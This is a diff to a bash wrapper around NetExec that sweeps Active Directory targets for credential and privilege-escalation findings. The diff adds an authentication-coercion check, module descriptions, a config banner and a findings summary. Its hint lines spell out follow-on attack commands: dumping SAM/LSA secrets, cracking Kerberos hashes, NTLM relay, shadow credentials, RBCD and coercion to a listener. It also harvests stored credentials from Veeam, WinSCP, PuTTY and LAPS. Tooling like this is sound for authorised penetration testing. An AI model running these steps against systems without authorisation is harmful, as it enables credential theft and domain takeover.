@@ -4,9 +4,10 @@
 # flags across one or more protocols against a target, in one shot, with
 # linpeas-style highlighting and "what to do next" hints on findings.
 #
-# Read-only / enumeration only. No exploits, no coercion, no file-write modules.
-# Edit the MODULE/NATIVE arrays below to change what runs (`nxc <proto> -L` and
-# `nxc <proto> --help` list everything available).
+# Read-only / enumeration only. Includes a coercion *check* (coerce_plus with no
+# LISTENER -> no callback is ever sent, it just reports which vectors are live).
+# No exploits, no file-write modules. Edit the MODULE/NATIVE arrays below to
+# change what runs (`nxc <proto> -L` and `nxc <proto> --help` list everything).
 #
 # Output goes to STDOUT by default. Pass -o <dir> to ALSO save clean (no-color)
 # per-protocol logs and roast hashes there. Verified against NetExec 1.5.1.
@@ -36,10 +37,33 @@ SMB_MODULES=(
   veeam               # Veeam stored creds
   winscp              # WinSCP saved sessions
   putty               # PuTTY saved sessions
+  coerce_plus         # auth-coercion vectors -- CHECK only, no LISTENER = no callback
 )
 WINRM_MODULES=()
 MSSQL_MODULES=(
   mssql_priv          # privesc paths on reachable MSSQL
+)
+
+# Short, human descriptions shown next to each module in the step line, so the
+# output reads "what is this check" instead of a bare module name.
+declare -A DESC=(
+  [maq]="machine-account quota (RBCD setup)"
+  [adcs]="AD CS enrollment servers / templates"
+  [get-desc-users]="passwords/hints in user descriptions"
+  [user-desc]="all object descriptions"
+  [whoami]="what the supplied creds resolve to"
+  [subnets]="AD sites & subnets"
+  [laps]="LAPS passwords readable by this principal"
+  [pre2k]="pre-2000 computer accounts (weak default pw)"
+  [gpp_password]="cpassword in SYSVOL Groups.xml"
+  [gpp_autologin]="autologon creds in SYSVOL"
+  [spider_plus]="crawl readable shares (metadata only)"
+  [enum_av]="installed AV/EDR"
+  [veeam]="Veeam stored creds"
+  [winscp]="WinSCP saved sessions"
+  [putty]="PuTTY saved sessions"
+  [coerce_plus]="auth-coercion vectors (check only)"
+  [mssql_priv]="privesc paths on reachable MSSQL"
 )
 
 usage() {
@@ -106,8 +130,9 @@ if [ -n "$OUTDIR" ]; then mkdir -p "$OUTDIR"; fi
 if [ "$USE_COLOR" -eq 1 ]; then
   RST=$'\e[0m'; CRIT=$'\e[1;91m'; WARN=$'\e[1;93m'
   INFO=$'\e[1;96m'; HDR=$'\e[1;95m'; HINT=$'\e[1;92m'
+  DIM=$'\e[90m'; BOLD=$'\e[1m'
 else
-  RST=''; CRIT=''; WARN=''; INFO=''; HDR=''; HINT=''
+  RST=''; CRIT=''; WARN=''; INFO=''; HDR=''; HINT=''; DIM=''; BOLD=''
 fi
 
 # Roast flags need a file target. Save into OUTDIR if given, else a temp dir we
@@ -177,23 +202,26 @@ colorize() {
 # Inspect a check's output for high-signal findings and print next-step hints.
 # Each unique hint is shown only once per run to avoid repeating on every check.
 declare -A SEEN_HINTS=()
+FINDINGS=()
 scan() {
   local out=$1
   hint() {
     [ -n "${SEEN_HINTS[$*]:-}" ] && return 0
     SEEN_HINTS[$*]=1
+    FINDINGS+=("$*")
     printf '%b\n' "${HINT}  ┗━► $*${RST}"
   }
   grep -qi  'Pwn3d!'                          <<<"$out" && hint "ADMIN on host -> dump creds: nxc smb <t> -u .. -p .. --sam --lsa  (or secretsdump.py)"
   grep -q   '\$krb5asrep'                      <<<"$out" && hint "AS-REP hash -> crack: hashcat -m 18200 hash.txt rockyou.txt"
   grep -q   '\$krb5tgs'                        <<<"$out" && hint "Kerberoast hash -> crack: hashcat -m 13100 hash.txt rockyou.txt"
   grep -qi  'cpassword'                        <<<"$out" && hint "GPP cpassword -> decrypt: gpp-decrypt <blob>  (AES key is public)"
-  grep -qiE 'ESC[0-9]+|Vulnerable'             <<<"$out" && hint "ADCS template vuln -> certipy find -vulnerable, then certipy req (see ESCx)"
+  grep -qiE 'ESC[0-9]+'                         <<<"$out" && hint "ADCS template vuln -> certipy find -vulnerable, then certipy req (see ESCx)"
   grep -qiE 'PKI Enrollment Server|Found CN'   <<<"$out" && hint "AD CS present -> certipy find -vulnerable -u <u>@<dom> -p <p> -dc-ip <ip> -stdout"
   grep -qiE 'signing *: *(False|None)'         <<<"$out" && hint "Signing OFF -> relay: ntlmrelayx.py -t ldap://<dc> -smb2support --delegate-access"
   grep -qiE 'GenericAll|GenericWrite|WriteDacl|WriteOwner|AddKeyCredentialLink|\bWRITE\b' <<<"$out" && hint "Writable ACL -> shadow creds (certipy shadow auto) / targeted kerberoast / RBCD"
   grep -qiE 'DONT_REQ_PREAUTH|password-not-required|PASSWD_NOTREQD' <<<"$out" && hint "AS-REP roastable / no-preauth acct -> nxc ldap <t> --asreproast hash.txt"
   grep -qiE 'UNCONSTRAINED'                    <<<"$out" && hint "Unconstrained deleg -> coerce DC auth + capture TGT (krbrelayx / printerbug)"
+  grep -qiE 'VULNERABLE, *(DFSCoerce|ShadowCoerce|PetitPotam|Printerbug|MSEven)' <<<"$out" && hint "Coercion vector live (this was a CHECK, no callback sent) -> point auth at a relay/listener: nxc smb <t> -M coerce_plus -o LISTENER=<you> + ntlmrelayx/krbrelayx (ESC8 or unconstrained-deleg host)"
   grep -qiE 'MachineAccountQuota: *[1-9]'      <<<"$out" && hint "MAQ>0 -> add a computer (addcomputer.py) to set up RBCD"
   grep -qiE 'ms-MCS-AdmPwd|msLAPS'             <<<"$out" && hint "LAPS readable -> creds are right there; use with nxc smb --local-auth"
   grep -qi  'KDC_ERR_WRONG_REALM'              <<<"$out" && hint "Wrong realm -> re-run roasting with -d <real-kerberos-realm> (see SMB banner domain)"
@@ -213,18 +241,35 @@ run_check() {                       # proto, nxc-args...
   return 0
 }
 
-section() { printf '%b\n' "\n${HDR}════════════════════ ${1^^} ════════════════════${RST}"; }
-step()    { printf '%b\n' "${INFO}[*] $1${RST}"; }
+section() {                         # proto-name
+  printf '%b\n' "\n${HDR}━━━━━━━━━━━ ${1^^} ${DIM}@ ${TARGET}${RST} ${HDR}━━━━━━━━━━━${RST}"
+}
+step()    { printf '%b\n' "${INFO}▸ $1${RST}"; }
 
 run_modules() {                     # proto, array-name
   local proto=$1; local -n modules=$2; local m
   for m in "${modules[@]}"; do
-    step "-M $m"
+    step "module ${BOLD}${m}${RST}${DESC[$m]:+ ${DIM}— ${DESC[$m]}}${RST}"
     run_check "$proto" -M "$m"
   done
 }
 
-printf '%b\n' "${HDR}### nxc-sweep -> ${TARGET}  (protocols: ${PROTOCOLS}, timeout: ${TIMEOUT}s)${RST}"
+# ---- config banner: makes "what / where / how" obvious at a glance --------- #
+if [ -z "$USER" ]; then           who="${DIM}(null session)${RST}"
+else                              who="$USER"; fi
+if   [ -n "$HASH" ]; then         creds="hash ${HASH:0:13}…"
+elif [ -n "$PASS" ]; then         creds="password set"
+else                              creds="${DIM}(empty password)${RST}"; fi
+[ "$KERBEROS" -eq 1 ] && creds="$creds ${DIM}+kerberos${RST}"
+out_to="${OUTDIR:+$OUTDIR/}"; [ -z "$out_to" ] && out_to="${DIM}stdout only${RST}"
+printf '%b\n' "${HDR}┏━━ nxc-sweep ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${RST}"
+printf '%b\n' "${HDR}┃${RST} ${BOLD}target${RST}    : ${TARGET}"
+printf '%b\n' "${HDR}┃${RST} ${BOLD}auth${RST}      : ${who} : ${creds}"
+printf '%b\n' "${HDR}┃${RST} ${BOLD}domain${RST}    : ${DOMAIN:-${DIM}(none)${RST}}"
+printf '%b\n' "${HDR}┃${RST} ${BOLD}protocols${RST} : ${PROTOCOLS}"
+printf '%b\n' "${HDR}┃${RST} ${BOLD}timeout${RST}   : ${TIMEOUT}s per check"
+printf '%b\n' "${HDR}┃${RST} ${BOLD}output${RST}    : ${out_to}"
+printf '%b\n' "${HDR}┗━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${RST}"
 IFS=',' read -r -a WANTED <<< "$PROTOCOLS"
 for proto in "${WANTED[@]}"; do
   case "$proto" in
@@ -255,9 +300,20 @@ for proto in "${WANTED[@]}"; do
   esac
 done
 
-printf '%b\n' "\n${HDR}### done${RST}"
-printf '%b\n' "${INFO}next: map paths with BloodHound and check ADCS:${RST}"
-printf '%b\n' "  bloodhound-python -u <u> -p <p> -d ${DOMAIN:-<domain>} -ns <dc-ip> -c All --zip"
-printf '%b\n' "  certipy find -u <u>@${DOMAIN:-<domain>} -p <p> -dc-ip <dc-ip> -vulnerable -stdout"
+# ---- findings recap: everything actionable in one place, no scrolling ----- #
+printf '%b\n' "\n${HDR}┏━━ findings — what to do next ━━━━━━━━━━━━━━━━${RST}"
+if [ "${#FINDINGS[@]}" -eq 0 ]; then
+  printf '%b\n' "${HDR}┃${RST} ${DIM}nothing high-signal flagged — skim the raw output above${RST}"
+else
+  printf '%b\n' "${HDR}┃${RST} ${BOLD}${#FINDINGS[@]} lead(s):${RST}"
+  for f in "${FINDINGS[@]}"; do
+    printf '%b\n' "${HDR}┃${RST} ${HINT}•${RST} $f"
+  done
+fi
+printf '%b\n' "${HDR}┗━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${RST}"
+
+printf '%b\n' "\n${INFO}then map the graph & ADCS:${RST}"
+printf '%b\n' "  ${DIM}bloodhound-python -u <u> -p <p> -d ${DOMAIN:-<domain>} -ns <dc-ip> -c All --zip${RST}"
+printf '%b\n' "  ${DIM}certipy find -u <u>@${DOMAIN:-<domain>} -p <p> -dc-ip <dc-ip> -vulnerable -stdout${RST}"
 [ -n "$OUTDIR" ] && printf '%b\n' "${INFO}saved logs -> ${OUTDIR}/${RST}"
 exit 0
